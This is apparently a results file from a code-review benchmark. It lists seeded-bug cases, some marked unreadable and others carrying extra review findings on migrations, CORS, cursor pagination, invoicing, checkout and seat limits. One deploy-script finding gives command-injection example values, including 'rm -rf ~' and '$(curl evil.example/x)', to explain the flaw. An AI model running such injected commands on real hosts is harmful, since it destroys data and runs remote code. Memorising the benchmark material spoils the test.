@@ -1,0 +1,123 @@
+== cache-invalidation-bulk-path
+UNREADABLE length
+
+== clean-ci-quoted-shell
+UNREADABLE length
+
+== clean-cors-url-parse
+UNREADABLE length
+
+== clean-money-integer-cents
+UNREADABLE length
+
+== clean-python-list-materialised
+UNREADABLE length
+
+== clean-rn-hooks-refactor
+UNREADABLE length
+
+== clean-sort-whitelist
+UNREADABLE length
+
+== clean-ssrf-guarded-webhook
+UNREADABLE length
+
+== clean-upsert-membership
+EXTRA [src/db/migrations/0021_memberships_unique.ts
+] Unique index migration can fail on existing duplicates
+: `CREATE UNIQUE INDEX` will abort the migration if any (org_id, user_id) rows already exist in `memberships`, which is plausible for a production table that has no unique constraint today. The `IF NOT EXISTS` clause does not help: it only skips creation when the index already exists, not when duplicates exist. The migration should either deduplicate/validate first or fail with a clear, actionable error so the deploy is not blocked by an opaque constraint violation.
+
+== cors-regex-unanchored
+EXTRA [src/http/cors.ts
+] Dev origins honored in production
+: isAllowedOrigin checks config.devOrigins unconditionally, so if CORS_DEV_ORIGINS is set (e.g. 'http://localhost:5173') it is honored even when NODE_ENV=production, reflecting localhost origins with credentials. Gate the dev-origin check on the environment.
+EXTRA [src/config.ts
+] Invalid CORS_MAX_AGE yields NaN
+: Number(process.env.CORS_MAX_AGE ?? 600) produces NaN for a non-numeric value, and String(NaN) is then sent as the Access-Control-Max-Age header, producing a malformed preflight response. Fall back to the default when the parsed value is not a finite positive number.
+
+== cursor-equal-timestamps
+EXTRA [src/feed/import.ts
+] Shared created_at for all imported rows
+: All rows in a chunk (and across chunks) are stamped with one `importedAt` captured once per call, instead of a per-row timestamp like the old `now()`. This collapses the feed's ordering/pagination granularity for imported data and directly triggers the timestamp-only cursor bug above. Use `now()` (or a per-row timestamp) in the INSERT instead of a fixed `importedAt`.
+EXTRA [src/feed/routes.ts
+] Cursor from last item of page
+: `nextCursor` is derived from `items[items.length - 1].createdAt`, i.e. the last row of the returned page, which is correct only when the cursor is a strict keyset. Because the filter is `created_at < cursor`, rows with the same timestamp as that last item are skipped on the next page. This is the same root cause as the repository issue but is where the cursor value is produced; the fix must be applied consistently in both places.
+
+== dst-day-boundary
+EXTRA [src/reports/usage.ts
+] Query range exceeds requested `to`
+: dailyUsage builds the query range from buckets[0].start to buckets[last].end
+
+== email-case-uniqueness
+UNREADABLE length
+
+== gha-github-script-injection
+EXTRA [.github/workflows/pr-triage.yml
+] sync-labels strips manual labels
+: sync-labels: true makes the labeler remove any label not matched by the labeler.yml rules. This includes labels added by the title step (type:*, breaking) on prior runs and any manually applied labels (e.g. needs-review, bug). On the next synchronize event the labeler removes them before the title step re-adds its own, and if the title step fails the labels are lost. Consider dropping sync-labels or scoping it.
+EXTRA [.github/workflows/pr-triage.yml
+] Unsafe arithmetic on empty values
+: "$((ADDITIONS + DELETIONS))" fails with a bash syntax error if additions/deletions are empty (e.g. unexpected event payloads), failing the step. Default them, e.g. "$(( ${ADDITIONS:-0} + ${DELETIONS:-0} ))".
+
+== jwt-aud-includes-substring
+EXTRA [src/auth/verify.ts
+] Mislabeled token errors
+: Every non-expired `jwt.verify` failure (malformed token, bad algorithm, not-yet-valid, etc.) is mapped to `invalid_signature`, so the `malformed` code is never used for genuinely malformed tokens and clients/logs get a misleading reason. `JsonWebTokenError` (the base class for malformed/invalid-algorithm errors) should be mapped to `malformed`.
+EXTRA [src/auth/middleware.ts
+] Required req.user type
+: The module augmentation declares `user: AuthUser` as required on `Request`, so TypeScript believes `req.user` is always set. Routes not behind `requireAuth` (or mounted after it) will read `req.user.id`/`.scopes` at runtime and crash with `undefined` while the type checker stays silent. Make it optional (`user?: AuthUser`) so callers must handle the missing case.
+
+== money-cents-float
+EXTRA [src/invoicing/totals.ts
+] Line totals disagree with net
+: Each line is floored individually (`lineTotal`) while `netCents` is floored from the raw sum, so `lines.reduce(netCents)` can differ from `netCents`. Example: two items at 9.99 each give lines of 998 + 998 = 1996, but net = 19.98 -> netCents 1997. Any consumer summing `lines` (e.g. `describeLines`) will not reconcile with the invoice total.
+EXTRA [src/invoicing/charge.ts
+] Amount now systematically undercharged
+: The previous code used `Math.round(totals.gross * 100)`; the new code charges `totals.grossCents`, which is floored (and, due to the `toCents` float bug, often one cent lower still). For a 12.20 gross this charges 1219 or 1220 instead of 1220, and for larger invoices the systematic undercharge grows. Fixing `toCents` to round (and deriving `grossCents` from rounded net) resolves this.
+
+== non-idempotent-payment-retry
+UNREADABLE length
+
+== order-by-injection
+UNREADABLE length
+
+== promise-all-partial-failure
+EXTRA [src/checkout/checkout.ts
+] Missing refund
+: The previous code refunded the payment when createShipment failed; the refundPayment import and call were removed. Now if chargeCustomer succeeds but createShipment (or orders.markPaid) fails, the customer is charged with no refund and no compensation, and the catch only releases stock and rethrows CheckoutError.
+EXTRA [src/checkout/checkout.ts
+] Unconditional releaseStock
+: releaseStock is called in the catch even when reserveStock itself failed (no reservation exists), and also when orders.markPaid throws after a shipment was created — releasing stock for an already-shipped order. If releaseStock throws, it masks the original CheckoutError and the route falls through to next(error) instead of returning 409/402.
+EXTRA [test/checkout/checkout.test.ts
+] Double checkout call
+: The out-of-stock test calls checkout(order) twice (once in the rejects assertion and again to capture the error), doubling reserveStock/releaseStock/markPaid side effects and making the assertions less reliable. Capture the error once and assert on it.
+
+== python-generator-twice
+EXTRA [etl/normalise.py
+] Z-Suffix Parsing
+: parse_timestamp() relies on datetime.fromisoformat(), which does not accept a trailing "Z" suffix on Python < 3.11. If the dump contains UTC timestamps written as e.g. "2026-03-01T10:00:00Z", normalise() will raise ValueError and the whole export fails. Either normalize "Z" to "+00:00" before parsing or document/enforce the accepted format.
+
+== rn-stale-effect-deps
+UNREADABLE length
+
+== shell-rsync-quoted-flags
+EXTRA [scripts/deploy.sh
+] Remote command injection via DEPLOY_PATH
+: `restart()` builds the remote command as `"cd '$DEPLOY_PATH' && npm ci ..."`. `$DEPLOY_PATH` is expanded by the local shell inside double quotes, so a path containing a single quote or `$(...)`/backticks is interpreted by the remote shell. E.g. `-p "x'; rm -rf ~; '"` or `-p '$(curl evil.example/x)'` executes arbitrary commands on the host. Pass the path as a separate argument to ssh (e.g. `ssh "$DEPLOY_HOST" bash -s -- "$DEPLOY_PATH" <<'EOF' ... EOF`) or quote it safely with `printf '%q'`.
+EXTRA [scripts/healthcheck.sh
+] Sleep after final failed attempt
+: The loop sleeps `$DELAY` even after the last failed attempt, so a fully unhealthy host waits ATTEMPTS*DELAY plus curl time (10*3s = 30s of sleeps plus up to 5s per curl), contradicting the docs' "up to 30 seconds" and adding needless delay before the failure is reported. Skip the sleep on the final iteration.
+
+== ssrf-webhook-test
+UNREADABLE length
+
+== toctou-seat-limit
+EXTRA [src/invitations/accept.ts
+] Non-Atomic Writes
+: The membership INSERT and markAccepted are separate statements with no transaction. If markAccepted fails (or the process crashes between them), the user is added as a member but the invitation stays pending; a retry then re-checks seats and inserts a duplicate membership row. Wrap both writes in one transaction.
+EXTRA [src/invitations/accept.ts
+] Unguarded Org Lookup
+: orgs[0] is dereferenced without checking it exists, and seatLimitFor(orgs[0].plan) can return undefined for a plan missing from SEAT_LIMITS (e.g., a new plan added to the DB but not the map). In that case seatsUsed >= undefined is false, so the limit is silently bypassed and the result carries seatLimit: undefined. Guard the missing org and the undefined limit.
+EXTRA [src/invitations/accept.ts
+] Duplicate Membership
+: The new code inserts a membership row without checking whether userId is already a member of the org (e.g., a user with a second pending invitation, or a retry after a partial failure). This can create duplicate membership rows for the same org/user. Check for an existing membership before inserting (or rely on a unique constraint and handle the conflict).
